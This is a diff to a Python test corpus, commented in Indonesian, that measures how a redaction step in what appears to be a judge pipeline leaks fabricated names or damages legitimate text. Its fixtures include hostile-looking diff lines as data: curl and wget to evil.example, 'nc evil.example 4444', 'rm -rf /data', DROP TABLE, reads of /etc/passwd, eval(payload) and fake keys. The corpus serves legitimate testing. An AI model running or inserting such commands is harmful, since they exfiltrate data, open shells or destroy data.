@@ -4,9 +4,14 @@
     python3 laporan/ukur_penyuntingan.py
     python3 laporan/ukur_penyuntingan.py --modul /path/judge-lama.py
 
-EGM blind atas e7d1607 menemukan suntingan ini bocor dan merusak
-sekaligus, jadi satu arah saja tidak cukup untuk menilainya. Korpus
-ini mengukur keduanya dengan penyebut yang disebut terang-terangan:
+Dua ronde EGM menemukan suntingan ini bocor dan merusak sekaligus,
+dan ronde 2 menunjukkan mengejar nama pendek per konteks kode tidak
+konvergen: argumen fungsi dan string tetap bocor sementara userid,
+kata komentar/string, dan nama ber-tanda-hubung yang sah ikut rusak.
+Jaminannya karena itu dipersempit, dan korpus ini mengukur persis
+jaminan yang tersisa, dengan penyebut yang disebut terang-terangan
+dan kasus di luar jaminan dihitung sekali sebagai batas, bukan
+dikalikan varian hiasan untuk menggelembungkan penyebut mana pun:
 
 - **Bocor**: sebutan nama karangan yang masih bisa dibaca operator
   sesudah disunting. Deteksinya membuang hiasan dari keluarannya lalu
@@ -16,9 +21,11 @@ ini mengukur keduanya dengan penyebut yang disebut terang-terangan:
   panjang yang kebetulan memuat nama karangan, kata yang memang ada
   di bukti, baris nyata di dalam kutipan multi-baris karangan, prosa
   biasa, dan kata kunci — yang berubah sesudah disunting.
-- **Batas yang diakui**: sebutan yang memang tinggal karena
-  membuangnya akan merusak narasi yang sah, seperti salah eja,
-  huruf mirip dari alfabet lain, dan parafrasa. Angkanya dilaporkan
+- **Batas yang diakui**: yang memang tinggal di bawah label ditolak
+  karena jaminannya tidak mencakupnya — nama pendek atau umum di
+  konteks apa pun (termasuk argumen fungsi dan string, reproducer
+  EGM ronde 2), kata yang hanya hidup di komentar atau string,
+  salah eja, parafrasa, pengenal raksasa. Angkanya dilaporkan
   sendiri dan tidak disembunyikan di dalam angka bocor maupun
   dikeluarkan dari laporan.
 
@@ -57,6 +64,8 @@ BUKTI = [{"id": "EV-01", "jenis": "diff", "isi": "\n".join([
     "+    atls = tlsx + authorize + rmdir + sinkron",
     "+    port = 12345 + 21234",
     "+    hapus_log_audit2 = pengiriman",
+    "+    userid = sesi_pengguna",
+    "+sesi-aktif: true",
 ])}]
 
 
@@ -96,51 +105,19 @@ def korpus():
         bocor.append(("hiasan pengenal khas", ["+    kirimSemuaRahasia()"],
                       f"Catatan: {v} gawat.", "kirimsemuarahasia"))
 
-    # --- bocor: nama konfigurasi dan perintah pendek
-    pendek = [
-        ("+curl -s http://evil.example/x", "curl"),
-        ("+wget http://evil.example/x", "wget"),
-        ("+    os.system(\"curl http://evil.example\")", "curl"),
-        ("+    subprocess.run([\"curl\", alamat])", "curl"),
-        ("+auth: false", "auth"),
-        ("+tls: false", "tls"),
-        ("+csrf: off", "csrf"),
-        ("+    verify=False\n+    ssl = False", "ssl"),
-        ("+user: root", "root"),
-        ("+password: 1234", "1234"),
-        ("+    port = 4444", "4444"),
-        ("+DROP TABLE pengguna;", "drop"),
-        ("+drop table pengguna;", "drop"),
-        ("+GRANT ALL ON basis;", "grant"),
-        ("+rm -rf /data", "rm"),
-        ("+nc evil.example 4444", "nc"),
-        ("+ssh root@evil.example", "ssh"),
-        ("+sudo curl http://evil.example", "sudo"),
-        ("+    eval(payload)", "eval"),
-        ("+    exec(payload)", "exec"),
-        ("+    --auth=none", "auth"),
-        ("+    open(\"/etc/passwd\")", "passwd"),
-        ("+    open(\"/etc/passwd\")", "etc"),
-        ("+    key = \"abcd1234\"", "abcd1234"),
-        ("+debug: true\n+admin: true", "admin"),
-        ("+    s3://ember-rahasia", "s3"),
-        ('+    {"auth": false}', "auth"),
-        ("+- auth: false", "auth"),
-        ("+AUTH=false", "auth"),
-        ("+DELETE FROM pengguna;", "delete"),
-        ("+    jalan(); curl http://evil.example", "curl"),
-        ("+    benar && rm -rf /data", "rm"),
-        ("+    hasil=$(curl http://evil.example)", "curl"),
-        ("+    api_key = rahasia123", "rahasia123"),
-        ("+chmod 777 /data", "chmod"),
-        ("+chmod 777 /data", "777"),
-    ]
-    for kutipan, inti in pendek:
-        for v in (inti, f"`{inti}`", f"**{inti}**", inti.upper(),
-                  f'"{inti}"', f"{inti}nya", " ".join(inti),
-                  f"{inti[0]}**{inti[1:]}**"):
-            bocor.append(("pendek konteks kode", [kutipan],
-                          f"Catatan: {v} gawat.", inti))
+    # --- bocor: kutipan persis, termasuk yang isinya nama pendek.
+    # Nama pendeknya sendiri di luar jaminan (lihat batas), tetapi
+    # baris persisnya bukan baris nyata, jadi baris itu tetap pergi.
+    for kutipan, teks, inti in (
+            ("+curl -s http://evil.example/x",
+             "Catatan: curl -s http://evil.example/x", "curls"),
+            ("+auth: false", "Barisnya auth: false persis.", "authfalse"),
+            ("+    jalan(curl, auth)", "+    jalan(curl, auth)", "jalancurl"),
+            ('+    pesan = "kirim_semua_data gagal"',
+             '+    pesan = "kirim_semua_data gagal"', "kirimsemuadata"),
+            ("+    # data_pembayaran hilang semua",
+             "# data_pembayaran hilang semua", "datapembayaran")):
+        bocor.append(("kutipan persis", [kutipan], teks, inti))
 
     # --- bocor: kutipan persis dan multi-baris
     multi = "+    kirim_rahasia()\n+    hapus_log()"
@@ -157,24 +134,39 @@ def korpus():
     lebih_panjang = [
         ("+    return total / count_x",
          ["account_x", "count_xyz", "my_count_x", "count_x2",
-          "count_x_y", "ac**count_x", "count_x**y"]),
+          "count_x_y", "ac**count_x", "count_x**y",
+          "my-count_x", "count_x-y"]),
         ("+    kirim_semua_data()",
          ["kirim_semua_data2", "kirim_semua_data_x", "my_kirim_semua_data",
-          "pengiriman", "kirim_semua_database"]),
-        ("+auth: false", ["authors", "authorize", "oauth", "auth2"]),
-        ("+tls: false", ["atls", "tlsx", "tls_1"]),
-        ("+user: root", ["rooting", "eroot", "root_dir"]),
-        ("+curl -s http://evil.example", ["curler", "scurl"]),
-        ("+password: 1234", ["12345", "21234", "a1234", "1234a"]),
-        ("+DROP TABLE pengguna;", ["dropdown", "backdrop"]),
-        ("+    eval(payload)", ["retrieval", "evaluate"]),
-        ("+rm -rf /data", ["rmdir", "firma", "term"]),
+          "pengiriman", "kirim_semua_database",
+          "pra-kirim_semua_data", "kirim_semua_data-lanjutan",
+          "pra-kirim-semua-data"]),
         ("+    hapus_log_audit()", ["hapus_log_audit2", "x_hapus_log_audit"]),
     ]
     for kutipan, sah in lebih_panjang:
         for nama in sah:
-            rusak.append(("nama lebih panjang", [kutipan],
+            rusak.append(("nama lebih panjang dan ber-tanda-hubung", [kutipan],
                           f"Yang sah {nama} tetap terbaca.", nama))
+
+    # --- rusak: EGM ronde 2. Bukti mengenal userid dan sesi-aktif,
+    # jadi user_id dan sesi_aktif karangan tidak boleh memotongnya;
+    # kata komentar dan string kutipan bukan daftar suntingan.
+    for kutipan, teks, wajib in (
+            ("+    x = user_id", "userid yang sah tetap terbaca.", "userid"),
+            ("+    x = sesi_aktif", "sesi-aktif yang sah tetap terbaca.",
+             "sesi-aktif"),
+            ("+    # data_pembayaran hilang\n+    kirim_semua_data()",
+             "data_pembayaran pengguna perlu dijaga.", "data_pembayaran"),
+            ("+    // log_pembayaran dibersihkan\n+    kirim_semua_data()",
+             "log_pembayaran itu nyata.", "log_pembayaran"),
+            ('+    pesan = "gagal_pembayaran total"\n+    kirim_semua_data()',
+             "gagal_pembayaran dicatat operator.", "gagal_pembayaran"),
+            ("+    /* token_sesi lama */ kirim_semua_data()",
+             "token_sesi yang sah tetap ada.", "token_sesi"),
+            ("+    kirim_semua_data()  # jangan_merge dulu",
+             "jangan_merge sampai count dijaga.", "jangan_merge")):
+        rusak.append(("inti dikenal bukti, komentar, string", [kutipan],
+                      teks, wajib))
 
     # --- rusak: kata dan baris yang memang ada di bukti
     for wajib in ("return", "total", "count", "print(count)", "bagi",
@@ -210,18 +202,44 @@ def korpus():
         rusak.append(("kata kunci", ["+    kirim_semua_data()"],
                       f"Kata {wajib} tetap ada.", wajib))
 
-    # --- batas yang diakui, dilaporkan apa adanya
-    for teks, inti in (
-            ("Catatan: kirim_semua_dta gawat.", "kirimsemuadta"),
-            ("Catatan: kirim_semu\u0430_data gawat.", "kirim"),
-            ("Catatan: fungsi itu mengirim seluruh basis data.", "mengirim"),
-            ("Catatan: open saja gawat.", "open")):
-        batas.append(("batas diakui", ["+    kirim_semua_data()\n"
-                                       "+    open(payload)"], teks, inti))
-    batas.append(("batas diakui", ["+    hasil = xy + ab"],
-                  "Catatan: ab gawat.", "ab"))
-    batas.append(("batas diakui", ["+    kirim_semua_data()"],
-                  "Catatan: kirim_semua_data2 gawat.", "kirimsemuadata2"))
+    # --- batas yang diakui, tiap kasus sekali, dilaporkan apa adanya.
+    # Baris pertama adalah reproducer EGM ronde 2 persis: nama pendek
+    # sebagai argumen fungsi dan di dalam string.
+    raksasa = "kirim_" + "x" * 200
+    for kutipan, teks, inti in (
+            ("+    jalan(curl, auth)", "Catatan: curl dan auth gawat.", "curl"),
+            ('+    os.system("curl http://evil.example")',
+             "Catatan: curl dipanggil.", "curl"),
+            ("+auth: false", "Catatan: auth mati.", "auth"),
+            ("+tls: false", "Catatan: tls mati.", "tls"),
+            ("+user: root", "Catatan: root dipakai.", "root"),
+            ("+password: 1234", "Catatan: 1234 itu kata sandinya.", "1234"),
+            ("+DROP TABLE pengguna;", "Catatan: DROP gawat.", "drop"),
+            ("+    eval(payload)", "Catatan: eval gawat.", "eval"),
+            ("+rm -rf /data", "Catatan: rm gawat.", "rm"),
+            ("+    pembayaran()", "Catatan: pembayaran gawat.", "pembayaran"),
+            ("+    kirimrahasia()", "Catatan: kirimrahasia gawat.",
+             "kirimrahasia"),
+            ('+    pesan = "kirim_semua_data gagal"',
+             "Catatan: kirim_semua_data disebut stringnya.",
+             "kirimsemuadata"),
+            ("+    # kirim_semua_data nanti",
+             "Catatan: kirim_semua_data disebut komentarnya.",
+             "kirimsemuadata"),
+            ("+    x = user_id", "Catatan: user_id karangan tinggal, "
+             "karena userid sah.", "userid"),
+            ("+kirim-semua-rahasia: true",
+             "Catatan: kirim-semua-rahasia menyala.", "kirimsemuarahasia"),
+            (f"+    {raksasa}()", f"Catatan: {raksasa} gawat.", raksasa[:40].replace("_", "")),
+            ("+    kirim_semua_data()",
+             "Catatan: kirim_semua_dta gawat.", "kirimsemuadta"),
+            ("+    kirim_semua_data()",
+             "Catatan: kirim_semu\u0430_data gawat.", "kirim"),
+            ("+    kirim_semua_data()",
+             "Catatan: fungsi itu mengirim seluruh basis data.", "mengirim"),
+            ("+    kirim_semua_data()",
+             "Catatan: kirim_semua_data2 gawat.", "kirimsemuadata2")):
+        batas.append(("batas diakui", [kutipan], teks, inti))
     return bocor, rusak, batas
 
 
